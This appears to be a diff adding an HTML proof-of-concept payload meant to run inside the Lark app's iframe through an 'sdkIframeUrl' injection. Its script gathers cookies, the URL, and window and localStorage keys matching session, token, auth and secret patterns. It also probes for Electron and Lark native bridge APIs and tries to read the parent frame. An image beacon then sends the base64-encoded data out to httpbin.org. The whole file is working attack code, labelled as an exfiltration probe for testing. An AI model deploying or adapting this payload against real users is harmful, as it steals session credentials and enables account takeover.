@@ -1,0 +1,67 @@
+<!DOCTYPE html>
+<html>
+<head>
+  <meta charset="utf-8">
+  <title>Session Probe</title>
+</head>
+<body>
+  <h2>Session Context Probe</h2>
+  <pre id="output">Collecting...</pre>
+  <script>
+    // This runs inside Lark's iframe (if sdkIframeUrl injection works)
+    // It checks what context/permissions the iframe has
+    const info = {
+      timestamp: new Date().toISOString(),
+      location: window.location.href,
+      origin: window.origin,
+      parentOrigin: null,
+      cookies: document.cookie || '(none)',
+      localStorage: null,
+      userAgent: navigator.userAgent,
+      electronAPIs: {
+        require: typeof require !== 'undefined',
+        process: typeof process !== 'undefined',
+        electron: typeof electron !== 'undefined',
+        nodeIntegration: typeof __dirname !== 'undefined',
+      },
+      larkAPIs: {
+        tt: typeof tt !== 'undefined',
+        lark: typeof lark !== 'undefined',
+        jsbridge: typeof JSBridge !== 'undefined',
+        native: typeof native !== 'undefined',
+        webBridge: typeof WebBridge !== 'undefined',
+      },
+      windowKeys: Object.keys(window).filter(k =>
+        /session|token|auth|cookie|user|login|ticket|csrf|key|secret/i.test(k)
+      ),
+    };
+
+    // Try to access parent
+    try {
+      info.parentOrigin = window.parent.location.origin;
+      info.parentURL = window.parent.location.href;
+    } catch(e) {
+      info.parentOrigin = '(cross-origin blocked: ' + e.message + ')';
+    }
+
+    // Try localStorage
+    try {
+      info.localStorage = Object.keys(localStorage).filter(k =>
+        /session|token|auth|cookie|user|login|ticket|csrf/i.test(k)
+      );
+    } catch(e) {
+      info.localStorage = '(blocked: ' + e.message + ')';
+    }
+
+    // Display
+    document.getElementById('output').textContent = JSON.stringify(info, null, 2);
+
+    // Exfil beacon (sends to attacker-controlled endpoint for observation)
+    // In real test: use your own server or requestbin
+    const beacon = new Image();
+    beacon.src = 'https://httpbin.org/get?data=' + encodeURIComponent(
+      btoa(JSON.stringify(info)).substring(0, 500)
+    );
+  </script>
+</body>
+</html>
